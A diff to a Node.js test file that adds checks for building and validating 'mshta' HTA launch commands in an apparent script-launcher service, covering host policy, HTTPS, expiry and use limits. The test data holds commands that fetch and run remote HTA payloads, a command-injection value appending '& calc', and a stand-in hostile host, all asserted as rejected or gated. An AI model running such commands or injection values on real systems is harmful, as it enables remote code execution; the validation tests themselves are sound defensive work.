@@ -2,12 +2,15 @@ import test from 'node:test'
 import assert from 'node:assert/strict'
 import {
   buildScriptCommand,
+  buildScriptHTACommand,
   buildScriptShortCommand,
+  buildScriptShortHTACommand,
   buildScriptDownloadURL,
   buildScriptListParams,
   buildScriptSavePayload,
   formatPresetParams,
   isLocalHTTPLauncherRecord,
+  isPlaintextHTACommand,
   isPrivateScriptHost,
   normalizeScriptRecord,
   parsePresetParams,
@@ -153,4 +156,45 @@ test('bare UUID launch commands and guarded custom short commands are accepted o
   const grant = { address: 'https://a.example.test', status: 'active', command: command.replace('123e4567-e89b-12d3-a456-426614174000.example.test', 'a.example.test'), expiresAt: null }
   assert.equal(buildScriptShortCommand({ shortAuthorization: grant }), grant.command)
   assert.equal(buildScriptShortCommand({ shortAuthorization: { ...grant, command: grant.command.replace('a.example.test', 'b.example.test') } }), '')
+})
+
+test('HTA long and short commands validate scheme, host policy, injection and consumed state', () => {
+  const httpsLong = 'mshta https://uuid.example.test/payload.hta'
+  const httpPublicLong = 'mshta http://uuid.example.test/payload.hta'
+  const httpLocalLong = 'mshta http://127.0.0.1:8060/abc/payload.hta'
+
+  assert.equal(isPlaintextHTACommand(httpPublicLong), true)
+  assert.equal(isPlaintextHTACommand(httpsLong), false)
+  assert.equal(isPlaintextHTACommand('powershell -c test'), false)
+
+  assert.equal(buildScriptHTACommand({ htaCommand: httpsLong }), httpsLong)
+  assert.equal(buildScriptHTACommand({ launcherAuthorization: { htaCommand: httpsLong } }), httpsLong)
+  assert.equal(buildScriptHTACommand({ htaCommand: httpLocalLong }), httpLocalLong)
+  assert.equal(buildScriptHTACommand({ htaCommand: httpPublicLong }), '')
+  assert.equal(buildScriptHTACommand({ htaCommand: httpPublicLong }, { allowHttp: true }), httpPublicLong)
+  assert.equal(buildScriptHTACommand({ htaCommand: 'mshta https://uuid.example.test/payload.hta & calc' }), '')
+  assert.equal(buildScriptHTACommand({ htaCommand: 'mshta https://uuid.example.test/other.hta' }), '')
+  assert.equal(buildScriptHTACommand({ htaCommand: httpsLong, billingMode: 'activation_code', runConsumedAt: '2026-11-21T09:00:00Z' }), '')
+
+  const now = Date.parse('2026-11-21T09:59:00Z')
+  const httpsGrant = {
+    address: 'https://a.example.test',
+    htaCommand: 'mshta https://a.example.test/payload.hta',
+    status: 'active',
+    expiresAt: '2026-11-21T10:00:00Z',
+  }
+  const httpGrant = {
+    address: 'https://a.example.test/team/run',
+    htaCommand: 'mshta http://a.example.test/team/run/payload.hta',
+    status: 'active',
+    expiresAt: null,
+  }
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: httpsGrant }, { now }), httpsGrant.htaCommand)
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: httpsGrant }, { now: Date.parse(httpsGrant.expiresAt) }), '')
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: { ...httpsGrant, status: 'disabled' } }, { now }), '')
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: { ...httpsGrant, maxUses: 1, usedCount: 1 } }, { now }), '')
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: { ...httpsGrant, htaCommand: 'mshta https://evil.example.test/payload.hta' } }, { now }), '')
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: httpGrant }), '')
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: httpGrant }, { allowHttp: true }), httpGrant.htaCommand)
+  assert.equal(buildScriptShortHTACommand({ shortAuthorization: httpsGrant, billingMode: 'activation_code', runConsumedAt: '2026-11-21T09:00:00Z' }, { now }), '')
 })
